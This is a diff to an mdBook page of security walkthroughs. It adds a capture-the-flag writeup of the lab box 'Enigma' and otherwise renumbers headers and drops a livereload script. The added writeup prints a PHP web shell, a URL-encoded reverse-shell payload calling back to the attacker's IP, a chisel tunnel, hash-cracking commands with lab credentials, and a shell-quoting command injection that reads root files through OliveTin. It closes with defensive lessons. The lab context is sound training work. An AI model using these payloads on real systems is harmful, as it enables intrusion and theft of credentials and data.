@@ -36,10 +36,10 @@
             const path_to_root = "";
             const default_light_theme = "light";
             const default_dark_theme = "navy";
-            window.path_to_searchindex_js = "searchindex-1d47263c.js";
+            window.path_to_searchindex_js = "searchindex-c5dc3281.js";
         </script>
         <!-- Start loading toc.js asap -->
-        <script src="toc-d024c734.js"></script>
+        <script src="toc-8f3c786c.js"></script>
     </head>
     <body>
     <div id="mdbook-help-container">
@@ -1028,6 +1028,248 @@ torch.save(Payload(), 'evil.pt')
 <p>And finally you can supply the root flag.</p>
 <p>Thank you, I hope you enjoyed this.</p>
 <div style="break-before: page; page-break-before: always;"></div>
+<h1 id="htb-enigma-writeup"><a class="header" href="#htb-enigma-writeup">HTB Enigma Writeup</a></h1>
+<p><strong>Target:</strong> <code>enigma.htb</code>
+<strong>Difficulty:</strong> Medium
+<strong>Attacker:</strong> <code>10.10.16.75</code></p>
+<h2 id="overview"><a class="header" href="#overview">Overview</a></h2>
+<p>Enigma chains together NFS misconfiguration, credential reuse across a mail
+stack and an internal ticketing system, a web RCE foothold, and a critical
+unauthenticated/low-priv command injection in <strong>OliveTin</strong> (CVE-2026-27626)
+for root. The box is a good example of how small misconfigurations and
+password reuse compound into full compromise.</p>
+<h2 id="recon-2"><a class="header" href="#recon-2">Recon</a></h2>
+<pre><code class="language-bash">nmap -sCV -A 10.129.232.101
+</code></pre>
+<pre><code>PORT     STATE SERVICE  VERSION
+22/tcp   open  ssh      OpenSSH 9.6p1 Ubuntu 3ubuntu13.16
+80/tcp   open  http     nginx 1.24.0 (Ubuntu)
+110/tcp  open  pop3     Dovecot pop3d
+111/tcp  open  rpcbind  2-4 (RPC #100000)
+143/tcp  open  imap     Dovecot imapd (Ubuntu)
+993/tcp  open  ssl/imap Dovecot imapd (Ubuntu)
+995/tcp  open  ssl/pop3 Dovecot pop3d
+2049/tcp open  nfs_acl  3 (RPC #100227)
+</code></pre>
+<p><code>rpcinfo -p</code> against port 111 confirmed a full NFS stack (<code>mountd</code>,
+<code>nlockmgr</code>, <code>status</code>, <code>nfs_acl</code>) alongside a Dovecot mail server (IMAP/POP3)
+and an nginx web front end.</p>
+<p>On checking the available mounts on NFS using:</p>
+<pre><code class="language-bash">showmount -e &lt;targetIP&gt;
+</code></pre>
+<p>I found a mount directory <strong>/var/onboarding</strong>, which had a wildcard ACL,
+meaning any host could mount it with no restriction. I mounted it to my
+machine using:</p>
+<pre><code class="language-bash">sudo mount -t nfs &lt;targetIP&gt;:/srv/nfs/onboarding /tmp/onboarding
+</code></pre>
+<p>The mount had a PDF with the creds of user <strong>kevin</strong> and the URL to the
+RoundCube webmail — <code>mail001.enigma.htb</code>. On logging into RoundCube, user
+Sarah had sent an email welcoming Kevin to the company. That was all that
+mailbox had to offer.</p>
+<h2 id="password-reuse"><a class="header" href="#password-reuse">Password Reuse</a></h2>
+<p>Something came to mind, so I tried the laziest possible move: reusing
+Kevin’s password to log in as Sarah. Surprisingly, it worked. That gave
+me another domain address and admin credentials for <strong>openSTAManager</strong>.</p>
+<h2 id="roundcube--openstamanager"><a class="header" href="#roundcube--openstamanager">Roundcube → openSTAManager</a></h2>
+<p>Password reuse surfaced working credentials across services:</p>
+<pre><code>URL:      http://support_001.enigma.htb
+Username: admin
+Password: Ne3s4rtars78s
+</code></pre>
+<p>This granted access to <strong>openSTAManager 2.9.8</strong>, an open-source PHP/MySQL
+ticketing and field-service management application.</p>
+<h2 id="foothold--web-shell--reverse-shell"><a class="header" href="#foothold--web-shell--reverse-shell">Foothold — Web Shell → Reverse Shell</a></h2>
+<p>The openSTAManager version had a vulnerability tagged CVE-2026-38751 that
+gave an RCE, as described in
+https://github.com/b0ySie7e/OpenSTAManager-RCE-Exploit-CVE-2026-38751.
+This gave a shell we could reach through:</p>
+<pre><code>http://support_001.enigma.htb/modules/shell/shell.php
+</code></pre>
+<p>Initial webshell:</p>
+<pre><code class="language-php">&lt;?php if(isset($_GET["c"])){echo "";system($_GET["c"]);echo "";} ?&gt;
+</code></pre>
+<p>Used to confirm command execution (<code>?c=id</code>), then to pivot to a full
+reverse shell. Listener on the attacker box:</p>
+<pre><code class="language-bash">nc -lvnp 2222
+</code></pre>
+<p>Reverse shell trigger (URL-encoded GET, avoids local shell-quoting issues
+around the nested single/double quotes in the PHP payload):</p>
+<pre><code>http://support_001.enigma.htb/modules/shell/shell.php?c=php+-r+%27%24sock%3Dfsockopen%2810.10.16.75%2C2222%29%3Bexec%28%22sh+%3C%263+%3E%263+2%3E%263%22%29%3B%27
+</code></pre>
+<p>Caught the connection as <code>www-data</code>, then upgraded to a full TTY:</p>
+<pre><code class="language-bash">python3 -c 'import pty; pty.spawn("/bin/bash")'
+# Ctrl+Z
+stty raw -echo; fg
+export TERM=xterm
+</code></pre>
+<h2 id="enumeration-as-www-data--finding-a-real-user"><a class="header" href="#enumeration-as-www-data--finding-a-real-user">Enumeration as www-data → Finding a Real User</a></h2>
+<p>With a shell as <code>www-data</code>, the next step was figuring out which local
+accounts were actually worth chasing. Checking <code>/etc/passwd</code>:</p>
+<pre><code class="language-bash">cat /etc/passwd
+</code></pre>
+<p>showed that almost every account on the box had <code>/usr/sbin/nologin</code> or
+<code>/bin/false</code> as its shell — standard service accounts — except for one:
+<strong>haris</strong>, which had a real login shell. That made haris the obvious
+target for lateral movement.</p>
+<p>While poking around the running processes and services, I noticed MySQL
+was running locally:</p>
+<pre><code class="language-bash">ss -lntp
+ps auxww | grep -i mysql
+</code></pre>
+<p>Since openSTAManager is a PHP/MySQL app, the natural next step was to
+check its own configuration file for database credentials rather than
+trying to brute-force MySQL blind.</p>
+<h2 id="database-access--user-hashes"><a class="header" href="#database-access--user-hashes">Database Access → User Hashes</a></h2>
+<p>openSTAManager’s config file disclosed its DB credentials in plaintext:</p>
+<pre><code class="language-php">$db_host     = 'localhost';
+$db_username = 'brollin';
+$db_password = 'Fri3nds@9099';
+$db_name     = 'openstamanager';
+</code></pre>
+<pre><code class="language-bash">mysql -u brollin -p'Fri3nds@9099' -h localhost openstamanager
+</code></pre>
+<p>Once in, I checked which database the application was actually using and
+dumped the user table:</p>
+<pre><code class="language-sql">mysql&gt; SELECT * FROM zz_users;
++----+----------+--------------------------------------------------------------+-------------------+
+| id | username | password                                                      | email             |
++----+----------+----------------------------------------------------------------+------------------+
+|  1 | admin    | $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu | admin@enigma.htb |
+|  2 | haris    | $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC | haris@enigma.htb |
++----+----------+----------------------------------------------------------------+------------------+
+</code></pre>
+<p>Both are bcrypt hashes (<code>$2y$10$...</code>). The <code>admin</code> row was a dead end even
+once cracked — that’s a web-app login (and I already had its plaintext
+from the earlier openSTAManager access), not a system account, and
+<code>root@enigma.htb</code>’s SSH only accepted public-key auth
+(<code>Permission denied (publickey)</code>) anyway. <strong>haris</strong>, on the other hand,
+was the one real shell account on the box — so his hash was the one worth
+cracking.</p>
+<h2 id="cracking-the-hash"><a class="header" href="#cracking-the-hash">Cracking the Hash</a></h2>
+<pre><code class="language-bash">john --wordlist=/usr/share/wordlists/rockyou.txt haris.hash
+john --show haris.hash
+</code></pre>
+<p>Recovered haris’s password, which turned out to be <code>bestfriends</code> — reused
+from elsewhere in the environment, consistent with the credential-reuse
+theme running through this whole box. From the <code>www-data</code> shell:</p>
+<pre><code class="language-bash">su haris
+</code></pre>
+<p>This dropped me into haris’s home directory, where the user flag was
+sitting waiting:</p>
+<pre><code class="language-bash">cat ~/user.txt
+</code></pre>
+<p>User flag retrieved. 🚩</p>
+<h2 id="enumeration-as-haris"><a class="header" href="#enumeration-as-haris">Enumeration as haris</a></h2>
+<p>A wider process listing revealed an interesting process running as root:</p>
+<pre><code class="language-bash">ps auxww
+</code></pre>
+<pre><code>root   1523  0.0  0.3 1238992 15176 ?  Ssl  19:05  0:00 /usr/local/bin/OliveTin
+</code></pre>
+<p><strong>OliveTin</strong> is a self-hosted web UI for running predefined shell commands
+at the click of a button. Its config confirmed it was bound to localhost
+only:</p>
+<pre><code class="language-yaml">listenAddressSingleHTTPFrontend: 127.0.0.1:1337
+</code></pre>
+<h2 id="pivoting-a-tunnel-to-olivetin"><a class="header" href="#pivoting-a-tunnel-to-olivetin">Pivoting a Tunnel to OliveTin</a></h2>
+<p>Using <code>chisel</code> to reach the loopback-only service from the attacker box.</p>
+<p>Attacker side (listener, reverse mode so the target can connect out):</p>
+<pre><code class="language-bash">./chisel_1.12.0_linux_amd64 server -p 7777 --reverse
+</code></pre>
+<p>Target side (as <code>haris</code>):</p>
+<pre><code class="language-bash">./chisel client 10.10.16.75:7777 R:1337:127.0.0.1:1337
+</code></pre>
+<p>OliveTin was then reachable in a browser at <code>http://localhost:1337</code>
+through the tunnel.</p>
+<h2 id="privilege-escalation--cve-2026-27626-olivetin-os-command-injection"><a class="header" href="#privilege-escalation--cve-2026-27626-olivetin-os-command-injection">Privilege Escalation — CVE-2026-27626 (OliveTin OS Command Injection)</a></h2>
+<p>OliveTin version <strong>3000.10.0</strong> is vulnerable to
+<a href="https://nvd.nist.gov/vuln/detail/CVE-2026-27626">CVE-2026-27626</a>: its
+shell-argument safety check (<code>checkShellArgumentSafety</code>) blocks several
+dangerous argument <em>types</em>, but not the <code>password</code> type. Any action that
+takes a <code>password</code>-typed argument passes unsanitized user input straight
+into <code>sh -c</code>.</p>
+<p>Pulling <code>/etc/OliveTin/config.yaml</code> showed the following action — which has
+exactly that <code>password</code>-typed argument:</p>
+<pre><code class="language-yaml">- title: Backup Database
+  id: backup_database
+  shell: "mysqldump -u {{ db_user }} -p'{{ db_pass }}' {{ db_name }} &gt; /opt/backups/backup.sql"
+  arguments:
+    - name: db_user
+      type: ascii_identifier
+      default: backup_svc
+    - name: db_pass
+      type: password
+    - name: db_name
+      type: ascii_identifier
+      default: production
+</code></pre>
+<p><code>authLocalUsers</code> was enabled with no users actually defined, and guest
+access was permitted — so the vulnerable action could be reached and
+triggered through the web UI directly without any real credentials.</p>
+<h3 id="the-quoting-gotcha"><a class="header" href="#the-quoting-gotcha">The quoting gotcha</a></h3>
+<p>The naive payload <code>; id #</code> does <strong>not</strong> work here, because the template
+places <code>{{ db_pass }}</code> <strong>inside an existing pair of single quotes</strong>:</p>
+<pre><code>-p'{{ db_pass }}'
+</code></pre>
+<p>Inside single quotes, shell metacharacters (<code>;</code>, <code>#</code>, etc.) are literal —
+they need to be escaped out of that quoting context first by supplying a
+leading <code>'</code> in the injected value.</p>
+<h3 id="working-payload"><a class="header" href="#working-payload">Working payload</a></h3>
+<p>Submitted via the “Backup Database” action’s <code>db_pass</code> field in the
+OliveTin web UI:</p>
+<pre><code>' ; cat /root/root.txt &gt; /tmp/pwned.txt #
+</code></pre>
+<p>Breaking down the resulting shell line:</p>
+<pre><code>mysqldump -u backup_svc -p'' ; cat /root/root.txt &gt; /tmp/pwned.txt # ' production &gt; /opt/backups/backup.sql
+</code></pre>
+<ul>
+<li><code>-p''</code> — a validly closed, empty password argument</li>
+<li><code>; cat /root/root.txt &gt; /tmp/pwned.txt</code> — the injected command, run as
+the OliveTin process’s privileges (root)</li>
+<li><code>#</code> — comments out the remainder of the original line, so the
+(nonexistent) <code>/opt/backups/</code> path is never reached, and the command
+always exits cleanly</li>
+</ul>
+<p>Because the master OliveTin process runs as <code>root</code>, the injected command
+executed with root privileges.</p>
+<h3 id="retrieving-the-flag"><a class="header" href="#retrieving-the-flag">Retrieving the flag</a></h3>
+<pre><code class="language-bash">cat /tmp/pwned.txt
+</code></pre>
+<p>Root flag retrieved. 🏁</p>
+<h2 id="timeline--attack-chain-summary"><a class="header" href="#timeline--attack-chain-summary">Timeline / Attack Chain Summary</a></h2>
+<ol>
+<li>NFS export (<code>/srv/nfs/onboarding</code>) mountable by anyone → onboarding
+material/hints.</li>
+<li>Password reuse → openSTAManager admin access
+(<code>support_001.enigma.htb</code>).</li>
+<li>Webshell via openSTAManager’s shell module → <code>www-data</code> reverse shell.</li>
+<li>Checked <code>/etc/passwd</code> as <code>www-data</code> → only <code>haris</code> had a real login
+shell; noticed MySQL running locally.</li>
+<li>openSTAManager config leaked plaintext MySQL creds (<code>brollin</code>).</li>
+<li>Dumped <code>zz_users</code> → bcrypt hashes for <code>admin</code> and <code>haris</code> (admin’s was
+a dead end — already-known web login, not a shell account).</li>
+<li>Cracked haris’s hash with rockyou.txt (<code>bestfriends</code>) → <code>su haris</code> →
+user flag.</li>
+<li>Found <strong>OliveTin</strong> running as root, bound to <code>127.0.0.1:1337</code>.</li>
+<li>Chisel tunnel to reach the loopback-only service.</li>
+<li>Exploited <strong>CVE-2026-27626</strong> (OliveTin <code>password</code>-type argument
+command injection) on the “Backup Database” action → root.</li>
+</ol>
+<h2 id="lessons--takeaways"><a class="header" href="#lessons--takeaways">Lessons / Takeaways</a></h2>
+<ul>
+<li><strong>NFS exports should never use a bare wildcard (<code>*</code>)</strong> for allowed
+hosts — restrict to specific IPs/subnets.</li>
+<li><strong>Password reuse</strong> across services (mail, ticketing system, DB, and a
+local shell account) was the single biggest multiplier in this
+chain — one leaked password opened multiple doors.</li>
+<li><strong>Internal admin tools (OliveTin) should never be treated as “safe”
+just because they’re loopback-only</strong> — a tunnel is all that’s needed to
+reach them, and if they run as root, any flaw in them is a root
+exploit.</li>
+<li><strong>Argument type allow-lists are brittle</strong>: OliveTin’s safety check used
+a type <em>blocklist</em> instead of an allowlist, and missed <code>password</code> —
+always default-deny unless a type is explicitly proven safe.</li>
+</ul>
+<div style="break-before: page; page-break-before: always;"></div>
 <h1 id="no_fa--cylab-walkthrough"><a class="header" href="#no_fa--cylab-walkthrough">No_FA — CyLab Walkthrough</a></h1>
 <p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/No_Fa/No_Fa.png" alt="no fa"><span class="img-wrapper"><img src="images/No_Fa/No_Fa.png" alt="no fa"></span></label></p>
 <p>As you can see from the description, this is a <a href="https://learn.cylabacademy.org/library/765?page=1&amp;category=1&amp;difficulty=2">CyLab</a> challenge. It’s a pretty straightforward lab, just start the instance and follow along below. When you launch it, you get a short brief on the scenario plus some hints, so feel free to unlock them if you get stuck.</p>
@@ -1111,7 +1353,7 @@ def login():
 <h1 id="devhub--hack-the-box-walkthrough"><a class="header" href="#devhub--hack-the-box-walkthrough">DevHub — Hack The Box Walkthrough</a></h1>
 <p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/devhub.png" alt="devhub"><span class="img-wrapper"><img src="images/DevHub/devhub.png" alt="devhub"></span></label></p>
 <p>DevHub is a medium-ranked Hack The Box machine, and honestly one of the more fun boxes I’ve done recently. MCP tooling, Jupyter kernels, a hidden Flask endpoint with something to hide. Grab a coffee, this one’s a ride.</p>
-<h2 id="recon-2"><a class="header" href="#recon-2">Recon</a></h2>
+<h2 id="recon-3"><a class="header" href="#recon-3">Recon</a></h2>
 <p>As always, step one is an nmap scan, so I know what I’m actually walking into.</p>
 <p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/DevHub/nmap.png" alt="nmap"><span class="img-wrapper"><img src="images/DevHub/nmap.png" alt="nmap"></span></label></p>
 <p>Three open ports to start. Time to add <code>devhub.htb</code> to <code>/etc/hosts</code> along with its IP.</p>
@@ -1998,7 +2240,7 @@ curl -s "http://target/cache/shell.php?cmd=find / -name flag.txt 2&gt;/dev/null"
 <p>In this report.. iam going to run ranging from recon tests to offensive tests so that i can come up with more valid attack chains and threat reports basing on  what the attacker can possibly do</p>
 <h2 id="executive-summary"><a class="header" href="#executive-summary">Executive Summary</a></h2>
 <p>This will be handeled after compiling the report.</p>
-<h2 id="recon-3"><a class="header" href="#recon-3">Recon</a></h2>
+<h2 id="recon-4"><a class="header" href="#recon-4">Recon</a></h2>
 <p>I ran my recon using the different tools of trade and methodologies that are listed by the MITRE-ATT&amp;CK framework.
 Below i will be detailing my walk throughs.</p>
 <p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bluecube/sub_domains.png" alt="sub_d"><span class="img-wrapper"><img src="images/bluecube/sub_domains.png" alt="sub_d"></span></label></p>
@@ -3259,7 +3501,7 @@ in front of the lockout mechanism itself, this is a distinction worth
 including in remediations: <strong>account lockout alone does not stop distributed or low-and-slow credential stuffing.</strong></p>
 <h2 id="kbet-and-uatkbetug"><a class="header" href="#kbet-and-uatkbetug">Kbet and uat.kbet.ug.</a></h2>
 <p>During the test, this being one of the busiest internet facing assets i discovered, i had to specifically give special attenssion to it in a perspective of an attacker.. most of the discoveries i found here were still reconnaisece based, but with deep analysis can lead to not only account take over but something bigger.</p>
-<h3 id="recon-4"><a class="header" href="#recon-4">recon</a></h3>
+<h3 id="recon-5"><a class="header" href="#recon-5">recon</a></h3>
 <p>I started with running a simple subdomain recon on the kbet.ug page to see how many different subdomains are associated with it.</p>
 <p><label class="checkbox-label"><input class="checkbox-img" type="checkbox"><img src="images/bluecube/uat_kbet.png" alt="kbet"><span class="img-wrapper"><img src="images/bluecube/uat_kbet.png" alt="kbet"></span></label></p>
 <p>As u can see.. I managed to uncover the staging and testing endpoint <strong>uat</strong>.
@@ -3456,22 +3698,6 @@ health_check_health_get  -&gt;  /health  [GET]
         <template id=fa-play><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 384 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M73 39c-14.8-9.1-33.4-9.4-48.5-.9S0 62.6 0 80V432c0 17.4 9.4 33.4 24.5 41.9s33.7 8.1 48.5-.9L361 297c14.3-8.7 23-24.2 23-41s-8.7-32.2-23-41L73 39z"/></svg></span></template>
         <template id=fa-clock-rotate-left><span class=fa-svg><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 512 512"><!--! Font Awesome Free 6.2.0 by @fontawesome - https://fontawesome.com License - https://fontawesome.com/license/free (Icons: CC BY 4.0, Fonts: SIL OFL 1.1, Code: MIT License) Copyright 2022 Fonticons, Inc. --><path d="M75 75L41 41C25.9 25.9 0 36.6 0 57.9V168c0 13.3 10.7 24 24 24H134.1c21.4 0 32.1-25.9 17-41l-30.8-30.8C155 85.5 203 64 256 64c106 0 192 86 192 192s-86 192-192 192c-40.8 0-78.6-12.7-109.7-34.4c-14.5-10.1-34.4-6.6-44.6 7.9s-6.6 34.4 7.9 44.6C151.2 495 201.7 512 256 512c141.4 0 256-114.6 256-256S397.4 0 256 0C185.3 0 121.3 28.7 75 75zm181 53c-13.3 0-24 10.7-24 24V256c0 6.4 2.5 12.5 7 17l72 72c9.4 9.4 24.6 9.4 33.9 0s9.4-24.6 0-33.9l-65-65V152c0-13.3-10.7-24-24-24z"/></svg></span></template>
 
-        <!-- Livereload script (if served using the cli tool) -->
-        <script>
-            const wsProtocol = location.protocol === 'https:' ? 'wss:' : 'ws:';
-            const wsAddress = wsProtocol + "//" + location.host + "/" + "__livereload";
-            const socket = new WebSocket(wsAddress);
-            socket.onmessage = function (event) {
-                if (event.data === "reload") {
-                    socket.close();
-                    location.reload();
-                }
-            };
-
-            window.onbeforeunload = function() {
-                socket.close();
-            }
-        </script>
 
 
         <script>
